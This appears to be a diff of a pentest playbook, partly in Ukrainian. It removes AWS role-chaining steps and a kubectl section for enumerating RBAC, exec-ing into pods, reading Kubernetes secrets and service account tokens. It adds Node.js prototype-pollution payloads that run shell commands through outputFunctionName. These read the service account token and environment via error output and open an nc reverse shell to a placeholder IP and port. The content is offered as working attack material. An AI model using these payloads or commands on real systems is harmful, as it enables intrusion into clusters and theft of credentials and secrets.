-export AWS_SECRET_ACCESS_KEY=<secret>
-export AWS_SESSION_TOKEN=<token>
-aws sts get-caller-identity
+### Read files via error reflection (blind RCE)
+```json
+{"__proto__": {"outputFunctionName": "x;require('child_process').execSync('cat /var/run/secrets/kubernetes.io/serviceaccount/token 1>&2; exit 1')//", "cache": false}}
+{"__proto__": {"outputFunctionName": "x;require('child_process').execSync('env 1>&2; exit 1')//", "cache": false}}
 ```
 
-### Enumerate elevated role policies (use previous role's IAM view permissions)
-```bash
-# If elevated role has no IAM read — use previous role to enumerate it
-aws iam list-attached-role-policies --role-name <elevated-role> --profile <previous-profile>
-aws iam get-policy-version --policy-arn <arn> --version-id v1 --profile <previous-profile>
+### Reverse shell — use exec not execSync
+```json
+{"__proto__": {"outputFunctionName": "x;require('child_process').exec('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc <IP> <PORT> >/tmp/f').toString()//"}}
 ```
 
-> Pattern: RoleA (IRSA) → `sts:AssumeRole` → RoleB (elevated) → DynamoDB/S3/Secrets Manager
-> Always enumerate ALL roles in the chain before executing — map the full path first.
-
----
-
-## kubectl — Pentest Playbook
-
-### Setup — inside a pod without kubeconfig
-kubectl автоматично підхоплює service account token якщо запускається всередині пода:
 ```bash
-# Перевір що token є
-ls /var/run/secrets/kubernetes.io/serviceaccount/
-
-# Якщо kubectl не в PATH — знайди бінарник
-find / -name kubectl 2>/dev/null
-/app/kubectl version
+nc -lvnp <PORT>
 ```
-
-### Who am I?
-```bash
-# Поточний service account
-kubectl config current-context
-# або через token
-cat /var/run/secrets/kubernetes.io/serviceaccount/token | cut -d. -f2 | base64 -d 2>/dev/null | python3 -m json.tool | grep sub
-# sub: system:serviceaccount:<namespace>:<serviceaccount-name>
-```
-
-### Enumerate permissions
-```bash
-# Поточний namespace
-kubectl auth can-i --list
-
-# Конкретний namespace
-kubectl auth can-i --list -n <namespace>
-
-# Перевірити одну дію
-kubectl auth can-i get secrets -n kube-system
-kubectl auth can-i exec pods -n analytics
-```
-
-### Namespace & resource discovery
-```bash
-kubectl get namespaces
-kubectl get pods -n <namespace>
-kubectl get pods -A                          # всі namespaces (якщо є права)
-kubectl get secrets -n <namespace>
-kubectl get serviceaccounts -n <namespace>
-kubectl get deployments -n <namespace>
-kubectl get cronjobs -n <namespace>
-kubectl describe pod <pod-name> -n <namespace>  # деталі пода + env vars
-```
-
-### Exec into a pod
-```bash
-# Інтерактивний shell
-kubectl exec -it <pod> -n <namespace> -- sh
-kubectl exec -it <pod> -n <namespace> -- bash
-
-# Одна команда без інтерактиву
-kubectl exec <pod> -n <namespace> -- env
-kubectl exec <pod> -n <namespace> -- cat /etc/passwd
-kubectl exec <pod> -n <namespace> -- cat /var/run/secrets/eks.amazonaws.com/serviceaccount/token
-```
-
-### Read secrets
-```bash
-kubectl get secret <name> -n <namespace> -o json
-# Values are base64 encoded
-kubectl get secret <name> -n <namespace> -o jsonpath='{.data.<key>}' | base64 -d
-```
-
-### Read pod logs
-```bash
-kubectl logs <pod> -n <namespace>
-kubectl logs <pod> -n <namespace> --previous   # якщо pod перезапустився
-```
-
-> `kubectl auth can-i --list` може повертати неповний список якщо кластер використовує webhook authorizer — warning "the list may be incomplete". Права реально є, просто webhook не підтримує self-review. Перевіряй конкретні дії через `can-i get secrets -n <ns>`.
-
----
-
-## EKS — RBAC Cross-Namespace Enumeration (kubectl)
-
-```bash
-# Current namespace permissions
-kubectl auth can-i --list
-
-# Specific namespace — check each non-default namespace
-kubectl auth can-i --list -n <namespace>
-
-# High-value permissions to look for
-# pods/exec   → exec into any pod in that namespace
-# secrets     → read all secrets
-# pods/log    → read pod logs (may contain creds)
-```
-
-> Default namespaces (ignore): `default`, `kube-system`, `kube-node-lease`, `kube-public`
-> Always check ALL custom namespaces — service account may have elevated rights in a different namespace than where its pod runs.
-
----
 
